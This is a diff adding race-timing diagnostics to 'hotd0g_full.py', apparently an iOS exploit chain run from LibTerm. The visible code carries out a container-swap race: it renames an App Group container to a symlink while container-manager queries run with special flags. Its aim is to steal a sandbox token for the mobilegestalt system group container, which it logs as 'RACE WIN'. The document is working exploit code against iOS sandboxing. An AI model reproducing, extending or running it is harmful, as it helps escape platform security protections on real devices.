@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # hotd0g full chain for iOS / LibTerm.
-# v1.6: + --race (splork container swap race for iOS 27.3+).
+# v1.7: race diagnostics (qtest 0xA300000000 + res/dt_swap/dur per attempt).
 # Usage:  python3 hotd0g_full.py --version
 #         python3 hotd0g_full.py --probe
 #         python3 hotd0g_full.py --adv
@@ -12,7 +12,7 @@ import os
 import sys
 import threading
 
-VERSION = "1.6"
+VERSION = "1.7"
 
 if len(sys.argv) > 1 and sys.argv[1] == "--version":
     print("hotd0g_full v" + VERSION)
@@ -787,6 +787,12 @@ if RACE:
         sys.exit("[-] no App Group container found")
     grp, container = chosen
     backup = AP + "/.hotd0g_swap_backup_" + os.path.basename(container)
+    try:
+        p3, tok3 = _q(grp, 3, 0xA300000000)
+        log("[*] qtest part3 flags=0xA300000000 (no swap): path=%s token=%s" % (
+            p3, "yes" if tok3 else "no"))
+    except Exception as ex:
+        log("[!] qtest:", repr(ex))
 
     # recover leftovers from an interrupted attempt
     try:
@@ -866,7 +872,10 @@ if RACE:
                 CM.container_query_operation_set_part(q, 3)
                 CM.container_query_operation_set_flags(q, 0xA300000000)
                 ready.set()
+                out["t_start"] = time.perf_counter()
                 res = CM.container_query_get_single_result(q)
+                out["t_end"] = time.perf_counter()
+                out["res"] = bool(res)
                 if res:
                     pp = CM.container_object_get_path(res)
                     if pp:
@@ -890,7 +899,9 @@ if RACE:
                 moved = True
                 os.rename(sym, container)
                 linked = True
+                t_swap = time.perf_counter()
             except OSError as ex:
+                t_swap = time.perf_counter()
                 log("[!] swap:", repr(ex))
             th.join(10)
             try:
@@ -905,8 +916,13 @@ if RACE:
 
             tok = out.get("token")
             path = out.get("path")
-            log("attempt %d delay=%d path=%s token=%s" % (
-                attempt, delay, path, "yes" if tok else "no"))
+            ts = out.get("t_start")
+            te = out.get("t_end")
+            dt_swap = ((t_swap - ts) * 1e6) if ts else -1
+            dur = ((te - ts) * 1e6) if (ts and te) else -1
+            log("attempt %d delay=%d res=%s path=%s token=%s dt_swap=%.0f dur=%.0f" % (
+                attempt, delay, out.get("res"), path, "yes" if tok else "no",
+                dt_swap, dur))
             if tok and "systemgroup.com.apple.mobilegestaltcache" in tok:
                 token = tok
                 log("[*] RACE WIN token path:",
